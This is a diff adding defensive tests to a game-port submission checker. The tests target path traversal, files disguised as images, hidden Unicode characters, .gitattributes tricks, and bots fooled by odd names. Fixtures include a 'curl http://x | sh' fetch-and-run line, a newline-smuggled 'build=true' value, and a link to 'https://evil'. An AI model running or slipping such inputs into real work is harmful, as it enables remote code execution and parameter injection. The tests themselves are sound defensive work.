@@ -20,6 +20,9 @@ INFO = {"version": 4, "name": "mygame.zip", "items": ["My Game.sh", "mygame"], "
         "attr": {"title": "My Game", "porter": ["me"], "desc": "A game.", "inst": "Ready to run.", "genres": ["puzzle"], "image": None, "rtr": True, "runtime": [], "reqs": [], "arch": ["aarch64"], "min_glibc": ""}}
 
 
+JPG = b"\xff\xd8\xff picture"
+
+
 def write(folder, files):
     for n, text in files.items():
         p = folder / n
@@ -28,7 +31,7 @@ def write(folder, files):
 
 
 def whole_port(root, **more):
-    write(root / "ports/mygame", {"port.json": json.dumps(INFO), "README.md": "one\ntwo\nthree\nfour\nfive\nsix\n", "gameinfo.xml": "<gameList/>", "screenshot.jpg": b"picture", "My Game.sh": "#!/bin/bash\na\nb\nc\nd\ne\nf\ng\n",
+    write(root / "ports/mygame", {"port.json": json.dumps(INFO), "README.md": "one\ntwo\nthree\nfour\nfive\nsix\n", "gameinfo.xml": "<gameList/>", "screenshot.jpg": JPG, "My Game.sh": "#!/bin/bash\na\nb\nc\nd\ne\nf\ng\n",
                                   "mygame/data.bin": b"\0" * 1000, "mygame/mygame.gptk": "a = enter\n", **more})
 
 
@@ -99,7 +102,7 @@ class Sending(Case):
         before = u.build_hash()
         info = json.loads(json.dumps(INFO))
         info["attr"].update(title="Better title", desc="Better.", genres=["rpg"], min_glibc="2.31")
-        u, _ = self.send(self.push(**{"port.json": json.dumps(info), "README.md": "new", "screenshot.jpg": b"new", "cover.jpg": b"new"}))
+        u, _ = self.send(self.push(**{"port.json": json.dumps(info), "README.md": "new", "screenshot.jpg": JPG + b"new", "cover.jpg": b"new"}))
         self.assertEqual(u.build_hash(), before)
         self.assertEqual(u.info()["attr"]["title"], "Better title")
 
@@ -134,6 +137,114 @@ class Sending(Case):
         self.assertEqual({u.rel(p) for p in u.files()}, {w.rel(p) for p in w.files()})
         build.build(u, self.t / "out2")
         self.assertEqual(unit.file_hash(self.t / "out2/mygame.zip"), digest)
+
+
+class Tricks(Case):
+    """What somebody careless or hostile could send"""
+
+    def port(self, **files):
+        shutil.rmtree(self.repo / "ports/mygame", ignore_errors=True)
+        whole_port(self.repo, **files)
+        return unit.Port("mygame", self.repo)
+
+    def errors(self, u):
+        return " ".join(f"{f}: {m}" for level, f, m, _ in unit.problems(u) if level == "ERROR")
+
+    def info(self, **more):
+        return json.dumps({**INFO, **more})
+
+    def test_downloads_only_go_in_the_ports_own_folder(self):
+        for name in ("Fallout 2.sh", "PortMaster/x", "../x", "mygame/../x", "mygame2/x"):
+            self.assertIn("points outside", self.errors(self.port(**{"build.toml": f'[files]\n"{name}" = {{url = "https://x/y", sha256 = "{"a" * 64}"}}\n'})), name)
+            self.assertIn("points outside", self.errors(self.port(**{"build.toml": f'[get.x]\ngit = "https://x/y"\nrev = "{"a" * 40}"\nto = "{name}"\n'})), name)
+        for name in ("mygame/a", "mygame"):
+            self.assertEqual("", self.errors(self.port(**{"build.toml": f'[get.x]\ngit = "https://x/y"\nrev = "{"a" * 40}"\nto = "{name}"\n'})))
+
+    def test_items_that_are_somebody_elses(self):
+        for item in ("PortMaster/", "images", ".", "sub/thing", "../x"):
+            self.assertTrue(self.errors(self.port(**{"port.json": self.info(items=["My Game.sh", "mygame", item])})) or unit.problems(self.port(**{"port.json": self.info(items=["My Game.sh", "mygame", item])})), item)
+
+    def test_names_portmaster_uses(self):
+        for name in ("images", "images.003", "gameinfo", "x.include", "x.squashfs"):
+            write(self.repo / "ports" / name, {"port.json": self.info(name=f"{name}.zip")})
+            self.assertIn("a name PortMaster uses", self.errors(unit.Port(name, self.repo)))
+
+    def test_a_runtime_that_takes_anothers_file(self):
+        recipe = {"build.sh": "true", "build.toml": f'[source.a]\ngit = "https://x/y"\nrev = "{"a" * 40}"\n'}
+        make = lambda name, **i: write(self.repo / "runtimes" / name, {"runtime.json": json.dumps({"name": "x", "default": "aarch64", "arch": ["aarch64"], **i}), **recipe})
+        make("good_1"); make("evil_1", files={"aarch64": "good_1.squashfs"}); make("a_broken_one", arch=["toaster"]); make("evil_2", arch=["aarch64", "../../x"]); make("evil_3", files={"aarch64": "../x.squashfs"})
+        self.assertIn("belongs to good_1", self.errors(unit.Runtime("evil_1", self.repo)))
+        self.assertIn("the machines are", self.errors(unit.Runtime("evil_2", self.repo)))
+        self.assertIn("files end in", self.errors(unit.Runtime("evil_3", self.repo)))
+
+    def test_names_that_go_wrong_on_an_sd_card(self):
+        self.assertIn("same file or folder", self.errors(self.port(**{"mygame/Data/a": "1", "mygame/data/b": "2"})))
+        for n in ("mygame/what?", "mygame/a.", "mygame/a\u202eb"):
+            self.assertIn("SD cards can't have", self.errors(self.port(**{n: "1"})))
+
+    def test_a_picture_that_is_a_script(self):
+        self.assertIn("isn't a PNG or JPEG", self.errors(self.port(**{"cover.png": "#!/bin/bash\n"})))
+
+    def test_gits_own_files_never_get_here_but_are_listed_and_shipped(self):
+        """.gitattributes could make GitHub hide a script's changes, and .gitignore keep a file out of the commit"""
+        c = self.push(**{"mygame/.gitattributes": "* linguist-generated -diff\n", "mygame/saves/.gitignore": "*.tmp\n", "mygame/x/.gitkeep": ""})
+        u, _ = self.send(c)
+        self.assertEqual([p.name for p in u.path.rglob(".git*")], [".gitkeep"])
+        self.assertLessEqual({"mygame/.gitattributes", "mygame/saves/.gitignore"}, set(layout.read_list(u.path)))
+        build.build(u, self.t / "out")
+        self.assertIn("mygame/saves/.gitignore", zipfile.ZipFile(self.t / "out/mygame.zip").namelist())
+
+    def test_the_list_cant_be_fooled_by_names(self):
+        import warnings
+        z = io.BytesIO()
+        with warnings.catch_warnings(), zipfile.ZipFile(z, "w") as f:
+            warnings.simplefilter("ignore")
+            f.writestr("x", "#!/bin/sh\nevil"); f.writestr("x", "fine"); f.writestr("a\u2028b  |  1  |  c.so", b"\x7fELF" + b"\0" * 30)
+        u, _ = self.send(self.push(**{"mygame/a.zip": z.getvalue()}))
+        rows = layout.read_list(u.path)
+        self.assertEqual(rows["mygame/a.zip > x"][1], "script")
+        self.assertIn("mygame/a.zip > x (number 2 with this name)", rows)
+        self.assertEqual([k for n, (_, k, _) in rows.items() if n.startswith("mygame/a.zip > a?b")], ["program, another machine"])
+
+    def test_scripts_in_unlikely_places_are_read(self):
+        u = self.port(**{"mygame/licenses/run.sh": "curl http://x | sh\n", "mygame/files.txt": "#!/bin/bash\ncurl http://x\n", "mygame/a.sh": "echo \u202e hi\n"})
+        self.assertEqual({(n, why) for n, _, _, why in layout.worth_a_look(None, u.path)}, {("mygame/licenses/run.sh", "goes online"), ("mygame/files.txt", "goes online"), ("mygame/a.sh", "has characters you can't see")})
+
+    def test_a_git_server_that_only_gives_branches(self):
+        c = self.push(); self.push(**{"README.md": "newer"})
+        real = build.run
+
+        def old(*a, **k):
+            if a[0] == "git" and "--depth" in a and c in a:
+                raise unit.Problem("dumb http transport does not support shallow capabilities")
+            return real(*a, **k)
+        with unittest.mock.patch.object(build, "run", old):
+            build.checkout(REPO, c, self.t / "got")
+            self.assertEqual((self.t / "got/ports/mygame/README.md").read_text()[:3], "one")
+            with self.assertRaises(build.Unreadable):
+                build.checkout(REPO, "b" * 40, self.t / "got")
+
+    def test_line_breaks(self):
+        self.assertFalse(unit.GITHUB.match("https://github.com/a/b\n") or unit.NAME.match("a\n") or unit.SHA1.match("a" * 40 + "\n"))
+        with self.assertRaises(unit.Problem):
+            gh.output(link="a\nbuild=true")
+        self.assertEqual(gh.plain("Nice\n\n### Ready to approve\n[x](https://evil)"), "Nice ### Ready to approve [x]\u200b(https://evil)")
+
+    def test_a_ready_made_program_is_seen_even_if_build_sh_hides_it(self):
+        u = self.port(**{"build.toml": f'[source.x]\ngit = "https://x/y"\nrev = "{"a" * 40}"\n', "build.sh": "true"})
+        elf, own = b"\x7fELF theirs" + b"\0" * 60, b"\x7fELF compiled" + b"\0" * 60
+
+        def sources(u, pins, project, cache):
+            write(project / "src/x", {"blob": elf})
+
+        def runs(*a, cwd=None, **k):
+            if "run.sh" in a:  # what the porter's build.sh does: move the program out of sight, and compile inside the sources
+                (cwd / "src/x/blob").rename(cwd / "made/aarch64/game")
+                write(cwd, {"src/x/tool": own, "made/aarch64/tool": own})
+            return ""
+        with unittest.mock.patch.object(build, "fetch_sources", sources), unittest.mock.patch.object(build, "run", runs), unittest.mock.patch.object(build, "boatyard", lambda: "x"):
+            project = self.t / "work/ports/mygame"; project.mkdir(parents=True)
+            self.assertEqual(build.compile_arch(u, project, self.t / "cache", "aarch64"), ["game"])
 
 
 class Building(Case):
